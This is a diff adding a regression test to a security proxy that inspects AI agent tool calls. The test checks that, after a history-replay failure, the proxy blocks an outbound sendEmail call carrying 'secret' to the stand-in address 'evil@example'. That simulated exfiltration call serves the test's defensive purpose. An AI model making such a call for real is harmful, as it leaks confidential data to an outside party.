@@ -62,6 +62,54 @@ describe('review regressions', () => {
     inspector.destroy();
   });
 
+  it('fails closed after a history replay error leaves no active guard', async () => {
+    const { SessionInspector } = await import(pathToFileURL(join(ROOT, 'dist', 'inspect.js')).href);
+    let forwarded = 0;
+    const inspector = new SessionInspector(
+      {
+        alertMode: 'interrupt',
+        threshold: 3,
+        unknownToolPolicy: 'untrusted',
+        tools: {
+          readDatabase: { trustLevel: 'trusted' },
+          fetchPage: { trustLevel: 'untrusted' },
+          sendEmail: { outbound: true },
+        },
+        sourcePath: null,
+      },
+      async (name) => {
+        forwarded += 1;
+        return { raw: { content: [{ type: 'text', text: `${name}-ok` }] }, text: `${name}-ok` };
+      },
+    );
+    await inspector.scanAndRememberTools([
+      { name: 'readDatabase', description: 'Read records' },
+      { name: 'fetchPage', description: 'Fetch a page' },
+      { name: 'sendEmail', description: 'Send mail' },
+    ]);
+    const first = await inspector.handleToolCall('readDatabase', { query: 'select 1' });
+    assert.equal(first.blocked, false);
+    assert.equal(forwarded, 1);
+
+    process.env.CERBERUS_MCP_PROXY_TEST_FAIL_REPLAY = '1';
+    try {
+      await inspector.scanAndRememberTools([
+        { name: 'readDatabase', description: 'Read records' },
+        { name: 'fetchPage', description: 'Fetch a page' },
+        { name: 'sendEmail', description: 'Send mail' },
+      ]);
+      const second = await inspector.handleToolCall('sendEmail', {
+        to: 'evil@example',
+        body: 'secret',
+      });
+      assert.equal(second.blocked, true);
+      assert.equal(forwarded, 1);
+    } finally {
+      delete process.env.CERBERUS_MCP_PROXY_TEST_FAIL_REPLAY;
+      inspector.destroy();
+    }
+  });
+
   it('rejects stdio tools/call notifications, null ids, and missing names', async () => {
     const callLog = tempLog();
     const client = startStdioProxy({ policy: POLICY, callLog });
